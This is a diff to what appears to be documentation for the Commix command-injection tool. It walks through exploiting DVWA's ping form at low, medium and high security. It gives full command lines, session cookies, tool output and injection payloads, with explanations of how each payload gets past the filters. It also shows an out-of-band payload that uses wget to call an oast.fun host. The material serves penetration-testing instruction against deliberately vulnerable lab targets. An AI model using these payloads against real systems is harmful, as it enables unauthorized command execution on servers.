@@ -40,35 +40,149 @@ Each example includes:
 
 #### 1. [Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
 
-Command injection vulnerability in `vulnerabilities/exec/`. DVWA offers multiple security levels, and each alters input sanitization behavior. 
+Command injection in `vulnerabilities/exec/`, through the `ip` parameter of the *Ping a device*
+form. The security level travels in the `security` cookie, next to the `PHPSESSID` of a logged-in
+session, so one command line serves every level - what changes is how much of the payload survives
+the application's filtering, and therefore which technique gets to prove the injection.
 
-Below are examples of exploiting each level:
+The runs below walk the levels in order. `--flush-session` is in each of them because the finding
+from the previous level would otherwise be resumed from the session file instead of tested again.
 
-**Low security**: Application applies minimal input checks, making it highly susceptible to straightforward command injection. Commix can exploit such targets easily using default payloads without the need for advanced evasion techniques.
+**Low security**: nothing is filtered. `;`, `&&` and `|` all chain a command of your own, so the
+parameter answers to every technique:
 
 ```bash
-python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" \
---data="ip=127.0.0.1&Submit=submit" \
+python commix.py --url="http://dvwa/vulnerabilities/exec/" \
+--data="ip=127.0.0.1&Submit=Submit" \
+--flush-session \
 --cookie="security=low; PHPSESSID=nq30op434117mo7o2oe5bl7is4"
 ```
 
-**Medium security**: Application introduces basic input validation to block obvious command injection attempts. Commix automatically adapts to these slightly hardened filters by applying encoding, separator manipulation, and evasion techniques to successfully inject and execute commands.
+```
+[14:50:50] [info] Heuristic (basic) test shows that POST parameter 'ip' might be injectable (identified command shell: 'POSIX').
+[14:50:50] [info] Testing the results-based classic command injection technique, please wait... (done)
+[14:50:50] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:50:50] [info] Testing if the injection point is a false positive, please wait... (done)
+[14:50:50] [info] POST parameter 'ip' appears to be injectable via results-based classic command injection technique.
+[14:50:50] [warning] Time-related response comparison requires a larger statistical model, please wait................................. (done)
+[14:50:51] [info] Testing the time-based blind command injection technique, please wait.... (done)
+[14:50:56] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:50:56] [info] Testing if the injection point is a false positive, please wait......... (done)
+[14:51:06] [info] POST parameter 'ip' appears to be injectable via time-based blind command injection technique.
+[14:51:06] [info] Testing the file-based blind command injection technique, please wait...
+Enter a writable directory to use for file operations (e.g. '/var/www/html/') /var/www/html/
+[14:51:06] [info] Attempting to create a file in directory '/var/www/html/' for execution output.
+Do you want to use a random file 'ZDLQRA.txt' to receive the execution output? [Y/n] Y
+Do you want to use the URL 'http://dvwa/ZDLQRA.txt' to receive the execution output? [Y/n] Y
+[14:51:06] [info] Continuing with the file-based blind command injection technique, please wait... (done)
+[14:51:06] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:51:06] [info] Testing if the injection point is a false positive, please wait... (done)
+[14:51:06] [info] POST parameter 'ip' appears to be injectable via file-based blind command injection technique.
+POST parameter 'ip' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Identified the following injection point(s):
+'ip' (POST):
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: TBK;echo LREPTF$((65+34))$(echo LREPTF)LREPTF;
+  * Technique: Time-based
+  * Type: Blind command injection
+  * Payload: TBK;XSO=$(echo XBFRJB);XSO1=${#XSO};sleep $((5*(6==$XSO1)));
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: TBK;echo ZDLQRA >/var/www/html/ZDLQRA.txt;
+[14:51:06] [info] Files left behind: /var/www/html/ZDLQRA.txt.
+[14:51:06] [info] Re-run with the '--os-shell' switch to access a command shell.
+```
 
-```bash  
-python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" \
---data="ip=127.0.0.1&Submit=submit" \
+**Medium security**: `;` and `&&` are removed from the parameter before it reaches the shell. A
+single `&` is not, so the classic technique carries on with that separator, while the two that
+follow it fall back to `|`:
+
+```bash
+python commix.py --url="http://dvwa/vulnerabilities/exec/" \
+--data="ip=127.0.0.1&Submit=Submit" \
+--flush-session \
 --cookie="security=medium; PHPSESSID=nq30op434117mo7o2oe5bl7is4"
 ```
 
-**High security**: Application introduces advanced input validation to block obvious command injection attempts. Commix can bypass advanced input sanitization and output filtering by using file-based injection techniques (`--technique=F`) in combination with a user-specified web root path (`--web-root`). 
-
-```bash  
-python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#" \
---data="ip=127.0.0.1&Submit=submit" \
---cookie="security=high; PHPSESSID=nq30op434117mo7o2oe5bl7is4" \
---technique=f \
---web-root="/var/www/html/"
 ```
+[14:52:06] [info] Heuristic (basic) test shows that POST parameter 'ip' might be injectable (identified command shell: 'POSIX').
+[14:52:06] [info] Testing the results-based classic command injection technique, please wait.... (done)
+[14:52:06] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:52:06] [info] Testing if the injection point is a false positive, please wait... (done)
+[14:52:06] [info] POST parameter 'ip' appears to be injectable via results-based classic command injection technique.
+[14:52:06] [warning] Time-related response comparison requires a larger statistical model, please wait................................. (done)
+[14:52:07] [info] Testing the time-based blind command injection technique, please wait...... (done)
+[14:52:12] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:52:12] [info] Testing if the injection point is a false positive, please wait........ (done)
+[14:52:22] [info] POST parameter 'ip' appears to be injectable via time-based blind command injection technique.
+[14:52:22] [info] Testing the file-based blind command injection technique, please wait...
+Enter a writable directory to use for file operations (e.g. '/var/www/html/') /var/www/html/
+[14:52:22] [info] Attempting to create a file in directory '/var/www/html/' for execution output.
+Do you want to use a random file 'DPYMEW.txt' to receive the execution output? [Y/n] Y
+Do you want to use the URL 'http://dvwa/DPYMEW.txt' to receive the execution output? [Y/n] Y
+[14:52:22] [info] Continuing with the file-based blind command injection technique, please wait... (done)
+[14:52:22] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:52:22] [info] Testing if the injection point is a false positive, please wait... (done)
+[14:52:22] [info] POST parameter 'ip' appears to be injectable via file-based blind command injection technique.
+POST parameter 'ip' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Identified the following injection point(s):
+'ip' (POST):
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: OMD&echo XOTASA$((98+14))$(echo XOTASA)XOTASA&
+  * Technique: Time-based
+  * Type: Blind command injection
+  * Payload: OMD|[ 6 -ne $(printf '%s' "SEXFOC" | wc -c) ]||sleep 5|:
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: OMD|echo DPYMEW >/var/www/html/DPYMEW.txt|:
+[14:52:22] [info] Files left behind: /var/www/html/DPYMEW.txt.
+[14:52:22] [info] Re-run with the '--os-shell' switch to access a command shell.
+```
+
+**High security**: the blacklist now takes `&`, `;`, `||`, `` ` ``, `-`, `$`, `(`, `)` and `|`
+*followed by a space*. A bare `|` still chains, but a payload that reads its own output back cannot
+be written without `$(` and `)`, so the classic and time-based ones are filtered down to something
+the shell no longer executes - the heuristic test says as much before either is tried. What survives
+the blacklist is `echo`, a redirect and a path, which is exactly the file-based payload, and the
+same command line falls through to it on its own. The only answer it needs is the writable
+directory, offered as `/var/www/html/` already:
+
+```bash
+python commix.py --url="http://dvwa/vulnerabilities/exec/" \
+--data="ip=127.0.0.1&Submit=Submit" \
+--flush-session \
+--cookie="security=high; PHPSESSID=nq30op434117mo7o2oe5bl7is4"
+```
+
+```
+[14:53:58] [warning] Heuristic (basic) test shows that POST parameter 'ip' might not be injectable.
+[14:53:58] [info] Testing the results-based classic command injection technique, please wait......... (done)
+[14:53:58] [warning] Time-related response comparison requires a larger statistical model, please wait................................. (done)
+[14:53:59] [info] Testing the time-based blind command injection technique, please wait.........
+[14:53:59] [info] Testing the file-based blind command injection technique, please wait...
+Enter a writable directory to use for file operations (e.g. '/var/www/html/') /var/www/html/
+[14:53:59] [info] Attempting to create a file in directory '/var/www/html/' for execution output.
+Do you want to use a random file 'WOBXMR.txt' to receive the execution output? [Y/n] Y
+Do you want to use the URL 'http://dvwa/WOBXMR.txt' to receive the execution output? [Y/n] Y
+[14:53:59] [info] Continuing with the file-based blind command injection technique, please wait..... (done)
+[14:53:59] [info] Identified a potential injection point on POST parameter 'ip'.
+[14:53:59] [info] Testing if the injection point is a false positive, please wait... (done)
+[14:53:59] [info] POST parameter 'ip' appears to be injectable via file-based blind command injection technique.
+POST parameter 'ip' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+Identified the following injection point with a total of 110 HTTP(S) requests:
+'ip' (POST):
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: YIJ|echo WOBXMR >/var/www/html/WOBXMR.txt|:
+[14:53:59] [info] Files left behind: /var/www/html/WOBXMR.txt.
+[14:53:59] [info] Re-run with the '--os-shell' switch to access a command shell.
+```
+
+Naming the technique that works (`--technique=f`) and the directory it writes into
+(`--web-root="/var/www/html/"`) finds the same thing for fewer requests - 45 instead of 110 - by not
+spending any on the two techniques this level defeats.
 
 ---
 
@@ -291,18 +405,18 @@ python commix.py --url="http://commix-testbed/scenarios/regular/POST/blind.php" 
 **Output:**  
 ```text
 [09:34:04] [info] Setting POST parameter 'addr' for tests.
-[09:34:04] [info] Performing heuristic (basic) test to the POST parameter 'addr'.
+[09:34:04] [info] Performing heuristic (basic) test on the POST parameter 'addr'.
 [09:34:06] [info] Using out-of-band 'oast.fun' interactsh server. Use '--oob-server' for a self-hosted one.
 [09:34:11] [info] Heuristic (basic) test shows that POST parameter 'addr' might be injectable (identified command shell: 'POSIX').
-[09:34:11] [info] Testing the out-of-band blind technique, please wait...... (done)
-[09:34:23] [info] POST parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind technique.
+[09:34:11] [info] Testing the out-of-band blind command injection technique, please wait...... (done)
+[09:34:23] [info] POST parameter 'addr' appears to be injectable via out-of-band (HTTPS) blind command injection technique.
 POST parameter 'addr' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
-Identified the following injection point with a total of 12 HTTP(s) requests:
+Identified the following injection point with a total of 12 HTTP(S) requests:
 'addr' (POST):
   * Technique: Out-of-band (HTTPS)
   * Type: Blind command injection
-  * Payload: DDM;wget -qO- https://s43o1hxvenmafqna7iyj8l46gv6mkprhw.oast.fun/DXKXBC$((1482+2187))DXKXBC #
-[09:34:24] [warning] Re-run with the '--os-shell' switch to access a command shell.
+  * Payload: DDM;wget -qO- https://s43o1hxvenmafqna7iyj8l46gv6mkprhw.oast.fun/DXKXBC$((1482+2187))DXKXBC;
+[09:34:24] [info] Re-run with the '--os-shell' switch to access a command shell.
 ```
 
 > [!NOTE]
